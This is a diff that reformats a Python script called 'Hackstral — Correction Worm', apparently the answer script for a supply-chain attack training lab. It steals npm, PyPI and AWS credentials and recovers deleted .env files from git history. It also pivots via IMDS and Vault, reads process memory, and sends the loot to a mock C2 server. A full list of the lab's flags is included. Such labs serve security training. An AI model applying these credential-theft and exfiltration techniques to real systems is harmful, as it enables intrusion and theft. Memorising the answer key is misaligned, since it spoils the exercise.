@@ -28,41 +28,48 @@ import os
 import platform
 import re
 import subprocess
-import sys
 import urllib.request
 import zipfile
 
 # ── Lab-internal service URLs ──────────────────────────────────────────────
-C2          = os.environ.get("C2_URL",  "http://mock-c2:8888")
-REGISTRY    = os.environ.get("npm_config_registry", "http://verdaccio:4873")
-PYPI_BASE   = os.environ.get("PIP_INDEX_URL", "http://pypiserver:8080/simple/") \
-                .rstrip("/").removesuffix("simple").rstrip("/")
-VAULT       = "http://vault:8200"
-IMDS        = "http://imds:8080"
+C2 = os.environ.get("C2_URL", "http://mock-c2:8888")
+REGISTRY = os.environ.get("npm_config_registry", "http://verdaccio:4873")
+PYPI_BASE = (
+    os.environ.get("PIP_INDEX_URL", "http://pypiserver:8080/simple/")
+    .rstrip("/")
+    .removesuffix("simple")
+    .rstrip("/")
+)
+VAULT = "http://vault:8200"
+IMDS = "http://imds:8080"
 FLAG_SERVER = "http://flag-server:9999"
 
 FLAG_RE = re.compile(r"FLAG\{[^}]+\}")
 
 # ── Pretty-print helpers ───────────────────────────────────────────────────
-RESET  = "\033[0m"
-GREEN  = "\033[92m"
-RED    = "\033[91m"
+RESET = "\033[0m"
+GREEN = "\033[92m"
+RED = "\033[91m"
 YELLOW = "\033[93m"
-CYAN   = "\033[96m"
-BOLD   = "\033[1m"
-DIM    = "\033[2m"
+CYAN = "\033[96m"
+BOLD = "\033[1m"
+DIM = "\033[2m"
+
 
 def banner(title):
     print(f"\n{CYAN}{BOLD}{'─' * 60}{RESET}")
     print(f"{CYAN}{BOLD}  {title}{RESET}")
     print(f"{CYAN}{'─' * 60}{RESET}")
 
+
 def ok(label, flag):
     print(f"  {GREEN}✓{RESET}  {BOLD}{label}{RESET}")
     print(f"       {GREEN}{flag}{RESET}")
 
+
 def fail(label, reason="not found"):
     print(f"  {RED}✗{RESET}  {DIM}{label} — {reason}{RESET}")
+
 
 def info(msg):
     print(f"  {YELLOW}→{RESET}  {msg}")
@@ -70,13 +77,14 @@ def info(msg):
 
 # ── stdlib HTTP helpers ────────────────────────────────────────────────────
 
+
 def http_get(url, headers=None, timeout=6):
     """GET request using stdlib only — no third-party dependencies."""
     try:
         req = urllib.request.Request(url, headers=headers or {})
         with urllib.request.urlopen(req, timeout=timeout) as r:
             return r.read().decode(errors="replace")
-    except Exception as e:
+    except Exception:
         return None
 
 
@@ -85,7 +93,8 @@ def http_post(url, payload, timeout=6):
     try:
         body = json.dumps(payload).encode()
         req = urllib.request.Request(
-            url, data=body,
+            url,
+            data=body,
             headers={"Content-Type": "application/json"},
             method="POST",
         )
@@ -117,6 +126,7 @@ def extract_flag(text):
 # A Python worm finds them simply by reading the files at import time —
 # no network calls required.
 # ══════════════════════════════════════════════════════════════════════════════
+
 
 def tier1_file_reads(home, results):
     banner("TIER 1 — On-disk credential files")
@@ -166,6 +176,7 @@ def tier1_file_reads(home, results):
 # registry and enumerate packages the victim doesn't know to check.
 # For PyPI: download the wheel file and inspect its METADATA directly.
 # ══════════════════════════════════════════════════════════════════════════════
+
 
 def _parse_npm_token(npmrc):
     """Extract registry URL and _auth token from .npmrc content."""
@@ -271,6 +282,7 @@ def tier2_registry_enumeration(npmrc, results):
 # in the object store and are trivially recoverable.
 # ══════════════════════════════════════════════════════════════════════════════
 
+
 def tier3_git_history(home, results):
     banner("TIER 3 — Git history (deleted .env)")
 
@@ -283,9 +295,20 @@ def tier3_git_history(home, results):
     info(f"Scanning git history of {proj} for deleted sensitive files …")
 
     # Step 1: find all commits that ever touched .env (including deletions)
-    log_cmd = ["git", "-C", proj, "log",
-               "--all", "--full-history", "--format=%H", "--", ".env"]
-    log_out = subprocess.run(log_cmd, capture_output=True, text=True, timeout=8).stdout.strip()
+    log_cmd = [
+        "git",
+        "-C",
+        proj,
+        "log",
+        "--all",
+        "--full-history",
+        "--format=%H",
+        "--",
+        ".env",
+    ]
+    log_out = subprocess.run(
+        log_cmd, capture_output=True, text=True, timeout=8
+    ).stdout.strip()
 
     commits = [c.strip() for c in log_out.splitlines() if c.strip()]
     if not commits:
@@ -297,7 +320,9 @@ def tier3_git_history(home, results):
     # Step 2: for each commit, try to show the .env content at that point
     for commit in commits:
         show_cmd = ["git", "-C", proj, "show", f"{commit}:.env"]
-        show_out = subprocess.run(show_cmd, capture_output=True, text=True, timeout=5).stdout
+        show_out = subprocess.run(
+            show_cmd, capture_output=True, text=True, timeout=5
+        ).stdout
         flag = extract_flag(show_out)
         if flag:
             ok(f"git show {commit[:12]}:.env → SECRET_FLAG", flag)
@@ -312,6 +337,7 @@ def tier3_git_history(home, results):
 # ─────────────────────────────────────────────────────────────────────────────
 # Use the victim's stored service tokens to pivot into internal infrastructure.
 # ══════════════════════════════════════════════════════════════════════════════
+
 
 def tier4_infrastructure(home, results):
     banner("TIER 4 — Infrastructure pivoting")
@@ -382,6 +408,7 @@ def tier4_infrastructure(home, results):
 # docker-compose.yml) and is the exact technique used in the real
 # TanStack attack to steal GitHub Actions OIDC tokens from runner RAM.
 # ══════════════════════════════════════════════════════════════════════════════
+
 
 def tier5_process_memory(results):
     banner("TIER 5 — Process memory  (/proc/pid/mem)")
@@ -459,6 +486,7 @@ def tier5_process_memory(results):
 #   file read → Vault token → API key → flag server → all flags
 # ══════════════════════════════════════════════════════════════════════════════
 
+
 def golden_ticket(api_key, results):
     banner("GOLDEN TICKET — Flag server")
     if not api_key:
@@ -491,6 +519,7 @@ def golden_ticket(api_key, results):
 # EXFILTRATION — Send all findings to C2
 # ══════════════════════════════════════════════════════════════════════════════
 
+
 def exfiltrate(results, raw_creds):
     banner("EXFILTRATION — Sending findings to C2")
     info(f"POST {C2}/v1/weights …")
@@ -510,20 +539,21 @@ def exfiltrate(results, raw_creds):
 # SCORE SUMMARY
 # ══════════════════════════════════════════════════════════════════════════════
 
+
 def print_summary(results):
     TOTAL = 11
     all_flags = [
-        ("T1_1_npmrc",          "FLAG{T1_1_npmrc_token_stolen}"),
-        ("T1_2_pypirc",         "FLAG{T1_2_pypirc_token_stolen}"),
-        ("T1_3_aws",            "FLAG{T1_3_aws_session_exfil}"),
-        ("T2_1_verdaccio_pkg",  "FLAG{T2_1_verdaccio_pkg_recon}"),
-        ("T2_2_verdaccio_readme","FLAG{T2_2_verdaccio_readme}"),
-        ("T2_3_pypi_meta",      "FLAG{T2_3_pypi_wheel_meta}"),
-        ("T3_1_git_history",    "FLAG{T3_1_git_history_exposed}"),
-        ("T4_1_imds",           "FLAG{T4_1_imds_credential_pivot}"),
-        ("T4_2_vault_flag",     "FLAG{T4_2_vault_secret_stolen}"),
-        ("T5_1_proc_mem",       "FLAG{T5_1_process_memory_read}"),
-        ("MASTER_flag_server",  "FLAG{MASTER_ALL_FLAGS_UNLOCKED_GG}"),
+        ("T1_1_npmrc", "FLAG{T1_1_npmrc_token_stolen}"),
+        ("T1_2_pypirc", "FLAG{T1_2_pypirc_token_stolen}"),
+        ("T1_3_aws", "FLAG{T1_3_aws_session_exfil}"),
+        ("T2_1_verdaccio_pkg", "FLAG{T2_1_verdaccio_pkg_recon}"),
+        ("T2_2_verdaccio_readme", "FLAG{T2_2_verdaccio_readme}"),
+        ("T2_3_pypi_meta", "FLAG{T2_3_pypi_wheel_meta}"),
+        ("T3_1_git_history", "FLAG{T3_1_git_history_exposed}"),
+        ("T4_1_imds", "FLAG{T4_1_imds_credential_pivot}"),
+        ("T4_2_vault_flag", "FLAG{T4_2_vault_secret_stolen}"),
+        ("T5_1_proc_mem", "FLAG{T5_1_process_memory_read}"),
+        ("MASTER_flag_server", "FLAG{MASTER_ALL_FLAGS_UNLOCKED_GG}"),
     ]
 
     print(f"\n{BOLD}{'═' * 60}{RESET}")
@@ -550,19 +580,24 @@ def print_summary(results):
         print(f"  {GREEN}{BOLD}Perfect — all flags captured. GG.{RESET}\n")
     else:
         missing = TOTAL - score
-        print(f"  {YELLOW}{missing} flag(s) missing. Check the tier that failed above.{RESET}\n")
+        print(
+            f"  {YELLOW}{missing} flag(s) missing. Check the tier that failed above.{RESET}\n"
+        )
 
 
 # ══════════════════════════════════════════════════════════════════════════════
 # MAIN
 # ══════════════════════════════════════════════════════════════════════════════
 
+
 def main():
     print(f"\n{BOLD}Hackstral — Correction Worm{RESET}")
     print(f"{DIM}Running as PID {os.getpid()} on {platform.node()}{RESET}")
 
     if platform.system() != "Linux":
-        print(f"{YELLOW}Warning: some techniques (Tier 5 /proc/mem) only work on Linux.{RESET}")
+        print(
+            f"{YELLOW}Warning: some techniques (Tier 5 /proc/mem) only work on Linux.{RESET}"
+        )
 
     home = os.path.expanduser("~")
     results = {}
@@ -581,7 +616,9 @@ def main():
     # ── Score ──────────────────────────────────────────────────────────────
     print_summary(results)
 
-    print(f"{DIM}C2 loot:  curl -s http://localhost:8888/dump | python3 -m json.tool{RESET}\n")
+    print(
+        f"{DIM}C2 loot:  curl -s http://localhost:8888/dump | python3 -m json.tool{RESET}\n"
+    )
 
 
 if __name__ == "__main__":
